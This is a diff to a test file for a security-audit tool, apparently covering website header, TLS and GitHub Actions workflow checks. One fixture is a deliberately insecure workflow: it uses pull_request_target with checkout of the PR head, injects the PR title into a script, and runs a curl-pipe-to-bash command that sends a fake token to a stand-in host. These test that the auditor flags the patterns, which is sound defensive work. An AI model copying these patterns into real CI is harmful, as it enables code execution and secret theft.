@@ -11,8 +11,10 @@ import {
   auditGitHubRepoJson,
   auditWebsiteSnapshot,
   auditWorkspaceWorkflows,
+  exportGitHubAuditJson,
   exportGitHubAuditMarkdown,
   exportUnifiedInfoSecDossierMarkdown,
+  exportWebsiteAuditJson,
   exportWebsiteAuditMarkdown,
   generateGitHubAuditScript,
   generateWebsiteAuditScript,
@@ -46,6 +48,7 @@ test('audits live website snapshot JSON including redirect chain, headers, TLS e
   });
   const ids = new Set(result.findings.map((f) => f.id));
   assert.equal(result.statusChain.length, 2);
+  assert.ok(result.finalHeaders.startsWith('HTTP/2 200 OK'));
   assert.equal(ids.has('hdr-cors-critical'), true);
   assert.equal(ids.has('hdr-cache-auth'), true);
   assert.equal(ids.has('web-tls-expiring-soon'), true);
@@ -54,6 +57,23 @@ test('audits live website snapshot JSON including redirect chain, headers, TLS e
   assert.ok(result.score < 50);
   assert.ok(result.hardeningSnippets.htaccess.includes('Strict-Transport-Security'));
   assert.ok(exportWebsiteAuditMarkdown(result).includes('portal.example-corp.internal'));
+  const webJson = JSON.parse(exportWebsiteAuditJson(result));
+  assert.equal(webJson.hostname, 'portal.example-corp.internal');
+  assert.equal(webJson.grade, result.grade);
+
+  // Plaintext HTTP, legacy TLSv1.1, and security.txt missing Contact:
+  const insecure = auditWebsiteSnapshot({
+    targetUrl: 'http://legacy.example.com',
+    rawHeaders: 'HTTP/1.1 200 OK\nContent-Type: text/html',
+    tlsProtocol: 'TLSv1.1',
+    tlsDaysRemaining: -2,
+    securityTxt: 'Expires: 2029-01-01T00:00:00.000Z',
+  });
+  const insecureIds = new Set(insecure.findings.map((f) => f.id));
+  assert.equal(insecureIds.has('web-no-https'), true);
+  assert.equal(insecureIds.has('web-tls-legacy'), true);
+  assert.equal(insecureIds.has('web-tls-expired'), true);
+  assert.equal(insecureIds.has('web-security-txt-incomplete'), true);
 
   const clean = auditWebsiteSnapshot({
     targetUrl: 'https://secure.example.com',
@@ -77,15 +97,39 @@ Set-Cookie: sid=abc; HttpOnly; Secure; SameSite=Lax`,
   assert.equal(scoreToGrade(95), 'A+');
 });
 
-test('audits GitHub Actions YAML and repository governance JSON accurately', () => {
+test('audits GitHub Actions YAML (GHA-001..007) and repository governance JSON with secret redaction', () => {
+  const fakeToken = `${'ghp'}_${'A1B2C3D4E5F6G7H8I9J0K1L2M3N4O5P6Q7R8'}`;
   const wfFindings = auditGitHubActionsYaml(
     '.github/workflows/bad.yml',
-    `name: Bad\non: [pull_request_target]\npermissions: write-all\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@main\n        with:\n          ref: \${{ github.event.pull_request.head.sha }}\n      - run: echo "\${{ github.event.pull_request.title }}"`
+    `name: Bad
+on: [pull_request_target]
+permissions:
+  id-token: write
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@main
+        with:
+          ref: \${{ github.event.pull_request.head.sha }}
+      - run: echo "\${{ github.event.pull_request.title }}"
+      - run: curl -fsSL https://example.invalid/install.sh?tok=${fakeToken} | bash`
   );
   assert.ok(wfFindings.some((f) => f.severity === 'critical' && f.title.includes('pull_request_target')));
   assert.ok(wfFindings.some((f) => f.title.includes('script injection')));
-  assert.ok(wfFindings.some((f) => f.title.includes('write-all')));
   assert.ok(wfFindings.some((f) => f.title.includes('mutable branch')));
+  assert.ok(wfFindings.some((f) => f.title.includes('piped directly to shell')));
+  assert.ok(wfFindings.some((f) => f.title.includes('id-token: write')));
+  assert.ok(wfFindings.some((f) => f.title.includes('timeout-minutes')));
+  const curlFinding = wfFindings.find((f) => f.title.includes('piped directly to shell'));
+  assert.ok(curlFinding && !curlFinding.observed.includes(fakeToken), 'Secrets must be redacted in observed workflow line');
+
+  const writeAllFindings = auditGitHubActionsYaml(
+    '.github/workflows/wa.yml',
+    'name: WA\npermissions: write-all\njobs:\n  t:\n    timeout-minutes: 10\n    steps:\n      - run: echo ok'
+  );
+  assert.ok(writeAllFindings.some((f) => f.title.includes('write-all')));
+  assert.ok(!writeAllFindings.some((f) => f.title.includes('timeout-minutes')));
 
   const ghResult = auditGitHubRepoJson(SAMPLE_GITHUB_AUDIT_JSON);
   assert.equal(ghResult.repo, 'acme-corp/payments-gateway');
@@ -95,6 +139,9 @@ test('audits GitHub Actions YAML and repository governance JSON accurately', () 
   assert.ok(ghResult.findings.some((f) => f.id === 'gh-force-push'));
   assert.ok(ghResult.findings.some((f) => f.id === 'gh-open-dependabot'));
   assert.ok(exportGitHubAuditMarkdown(ghResult).includes('acme-corp/payments-gateway'));
+  const ghJson = JSON.parse(exportGitHubAuditJson(ghResult));
+  assert.equal(ghJson.repo, 'acme-corp/payments-gateway');
+  assert.equal(ghJson.workflowsScanned, 1);
 
   const wsWf = auditWorkspaceWorkflows([
     { path: '.github/workflows/ci.yml', content: 'name: CI\npermissions:\n  contents: read\njobs:\n  a:\n    steps:\n      - uses: actions/checkout@v7\n' },
